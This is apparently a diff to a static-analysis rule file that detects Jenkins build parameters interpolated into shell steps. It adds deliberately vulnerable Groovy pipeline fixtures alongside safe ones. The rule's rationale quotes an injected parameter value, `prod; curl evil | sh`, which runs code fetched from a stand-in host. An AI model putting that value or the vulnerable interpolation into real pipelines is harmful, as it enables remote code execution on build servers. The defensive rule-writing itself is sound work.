@@ -129,7 +129,7 @@
     "pack": "groovy",
     "severity": "error",
     "title": "Build parameter interpolated into a shell step",
-    "rationale": "Groovy interpolates a double-quoted string before the sh, bat, powershell or pwsh step passes it to the command interpreter, so `sh \"deploy ${params.TARGET}\"` runs whatever text the person who started the build typed: `prod; curl evil | sh` is a valid string parameter. Jenkins' pipeline documentation calls this out as injection. A `params.*` value, or a parameter the pipeline declares used through `env` or by its bare name, is an error; a branch, tag, pull request title or commit author name from the SCM (`env.BRANCH_NAME`, `env.CHANGE_TITLE`) is a warning, since whoever pushes a branch chooses it. Boolean parameters, build numbers and other Jenkins-controlled values are not reported.",
+    "rationale": "Groovy interpolates a double-quoted string before the sh, bat, powershell or pwsh step passes it to the command interpreter, so `sh \"deploy ${params.TARGET}\"` runs whatever text the person who started the build typed: `prod; curl evil | sh` is a valid string parameter. Jenkins' pipeline documentation calls this out as injection. A `params.*` value, or a parameter the pipeline declares used through `env` or by its bare name, is an error; a branch, tag, pull request title or commit author name from the SCM (`env.BRANCH_NAME`, `env.CHANGE_TITLE`) is a warning, since whoever pushes a branch chooses it. A local variable assigned one of these values earlier in the file (`def t = params.TARGET`, or a command string built from one) is reported where it reaches the step. Boolean parameters, build numbers and other Jenkins-controlled values are not reported.",
     "hint": "Use a single-quoted script and let the shell expand the variable: sh 'deploy \"$TARGET\"' (parameters are environment variables), or withEnv.",
     "languages": [
       "groovy"
@@ -251,6 +251,94 @@
               {"op": "+", "old": null, "new": 14, "text": "        }", "hit": false},
               {"op": "+", "old": null, "new": 15, "text": "    }", "hit": false},
               {"op": "+", "old": null, "new": 16, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "bad",
+        "note": "A local copy of a parameter is the same text: the alias does not clean it.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    def target = params.TARGET", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "    stage('Deploy') {", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "        sh \"./deploy.sh ${target}\"", "hit": true},
+              {"op": "+", "old": null, "new": 5, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 6, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "bad",
+        "note": "The parameter reaches the step through two locals and a command built as a GString.",
+        "files": [
+          {
+            "path": "vars/release.groovy",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "def call() {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    String version = params.VERSION", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "    def cmd = \"git tag v${version}\"", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "    sh(cmd)", "hit": true},
+              {"op": "+", "old": null, "new": 5, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "good",
+        "note": "withEnv hands the value to the shell as an environment variable it expands as data.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    withEnv([\"TARGET=${params.TARGET}\"]) {", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "        sh './deploy.sh \"$TARGET\"'", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "good",
+        "note": "A local assigned a literal holds text the pipeline author wrote.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    def target = 'staging'", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "    sh \"./deploy.sh ${target}\"", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "}", "hit": false}
             ]
           }
         ]
